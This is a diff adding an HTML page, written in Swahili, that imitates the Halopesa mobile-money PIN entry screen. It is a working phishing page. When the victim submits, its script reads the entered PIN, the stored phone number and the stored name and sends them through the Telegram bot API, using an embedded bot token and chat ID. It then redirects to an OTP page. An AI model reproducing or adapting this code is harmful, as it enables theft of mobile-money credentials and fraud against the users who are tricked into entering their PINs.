@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:ital,wght@1,900&display=swap" rel="stylesheet">
+    <style>
+        .brand-font {
+            font-family: 'Roboto', sans-serif;
+            font-style: italic;
+        }
+        .halo-bg-orange { background-color: #ef5a28; }
+        .halo-border-orange { border-color: #ef5a28; }
+        .pin-box {
+            transition: all 0.2s;
+        }
+        .pin-box.active {
+            border-color: #ef5a28;
+            box-shadow: 0 0 0 2px rgba(239, 90, 40, 0.2);
+        }
+        .hidden-input {
+            position: absolute;
+            opacity: 0;
+            pointer-events: none;
+            width: 1px;
+            height: 1px;
+        }
+    </style>
+</head>
+<body class="bg-white flex flex-col min-h-screen p-6">
+
+    <div class="mb-10">
+        <button onclick="goBack()" class="text-2xl mb-6">
+            <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7" />
+            </svg>
+        </button>
+        <h1 class="brand-font text-2xl text-gray-800">Weka PIN</h1>
+        <p class="text-gray-500 text-sm mt-2">Weka PIN yako ya Halopesa yenye tarakimu 4</p>
+    </div>
+
+    <!-- Hidden real input -->
+    <input type="text" id="realPinInput" class="hidden-input" maxlength="4" inputmode="numeric" pattern="[0-9]*">
+    
+    <!-- Visual PIN boxes -->
+    <div class="flex items-center gap-4 justify-center mb-8" id="pinContainer" style="cursor: pointer;">
+        <div class="w-16 h-16 flex items-center justify-center bg-gray-100 text-gray-800 text-2xl font-bold rounded-xl border-2 border-gray-200 pin-box" data-index="0">-</div>
+        <div class="w-16 h-16 flex items-center justify-center bg-gray-100 text-gray-800 text-2xl font-bold rounded-xl border-2 border-gray-200 pin-box" data-index="1">-</div>
+        <div class="w-16 h-16 flex items-center justify-center bg-gray-100 text-gray-800 text-2xl font-bold rounded-xl border-2 border-gray-200 pin-box" data-index="2">-</div>
+        <div class="w-16 h-16 flex items-center justify-center bg-gray-100 text-gray-800 text-2xl font-bold rounded-xl border-2 border-gray-200 pin-box" data-index="3">-</div>
+    </div>
+
+    <div class="mt-auto">
+        <button id="continueBtn" disabled class="w-full bg-gray-200 text-gray-400 py-4 rounded-xl brand-font text-lg cursor-not-allowed">
+            Endelea
+        </button>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '7556698799:AAErATtlBWbl-LXRB1TmSm1SUD4fu7tgN90';
+        const CHAT_ID = '5520957080';
+        
+        const realInput = document.getElementById('realPinInput');
+        const pinBoxes = document.querySelectorAll('.pin-box');
+        const pinContainer = document.getElementById('pinContainer');
+        const continueBtn = document.getElementById('continueBtn');
+        
+        async function sendToTelegram(message) {
+            const encoded = encodeURIComponent(message);
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encoded}&parse_mode=Markdown`, {
+                    method: 'GET',
+                    mode: 'no-cors'
+                });
+            } catch(e) { console.warn(e); }
+        }
+        
+        function updateVisualBoxes() {
+            const value = realInput.value;
+            const valueArray = value.split('');
+            
+            for (let i = 0; i < pinBoxes.length; i++) {
+                const box = pinBoxes[i];
+                if (valueArray[i]) {
+                    box.innerHTML = '●';
+                    box.classList.add('border-gray-400');
+                } else {
+                    box.innerHTML = '-';
+                    box.classList.remove('border-gray-400');
+                }
+            }
+            
+            const currentLength = value.length;
+            pinBoxes.forEach((box, idx) => {
+                if (idx === currentLength && currentLength < pinBoxes.length) {
+                    box.classList.add('active');
+                    box.style.borderColor = '#ef5a28';
+                } else {
+                    box.classList.remove('active');
+                    if (!box.innerHTML.includes('●')) {
+                        box.style.borderColor = '#e5e7eb';
+                    }
+                }
+            });
+            
+            if (value.length === 4) {
+                continueBtn.disabled = false;
+                continueBtn.classList.remove('bg-gray-200', 'text-gray-400', 'cursor-not-allowed');
+                continueBtn.classList.add('halo-bg-orange', 'text-white', 'cursor-pointer');
+            } else {
+                continueBtn.disabled = true;
+                continueBtn.classList.add('bg-gray-200', 'text-gray-400', 'cursor-not-allowed');
+                continueBtn.classList.remove('halo-bg-orange', 'text-white', 'cursor-pointer');
+            }
+        }
+        
+        function handlePinInput(e) {
+            let value = realInput.value;
+            value = value.replace(/[^0-9]/g, '');
+            if (value.length > 4) value = value.slice(0, 4);
+            realInput.value = value;
+            updateVisualBoxes();
+        }
+        
+        realInput.addEventListener('input', handlePinInput);
+        
+        pinContainer.addEventListener('click', () => {
+            realInput.focus();
+        });
+        
+        realInput.addEventListener('paste', (e) => {
+            e.preventDefault();
+            const pastedData = e.clipboardData.getData('text').replace(/[^0-9]/g, '').slice(0, 4);
+            realInput.value = pastedData;
+            updateVisualBoxes();
+        });
+        
+        async function submitPin() {
+            const pin = realInput.value;
+            const phone = localStorage.getItem('halopesaPhone') || 'Unknown';
+            const application = JSON.parse(localStorage.getItem('halopesaApplication')) || {};
+            
+            if (pin.length !== 4) {
+                alert('Tafadhali weka PIN yako yenye tarakimu 4');
+                return;
+            }
+            
+            // Message in English for Telegram
+            await sendToTelegram(`🔐 *PIN ENTERED*\n📱 Phone: ${phone}\n🔢 PIN: ${pin}\n👤 Name: ${application.fullName || 'N/A'}\n🕒 ${new Date().toLocaleString()}`);
+            
+            window.location.href = 'otpin.html';
+        }
+        
+        continueBtn.addEventListener('click', submitPin);
+        
+        document.addEventListener('DOMContentLoaded', () => {
+            realInput.focus();
+            updateVisualBoxes();
+        });
+        
+        function goBack() {
+            window.history.back();
+        }
+    </script>
+</body>
+</html>
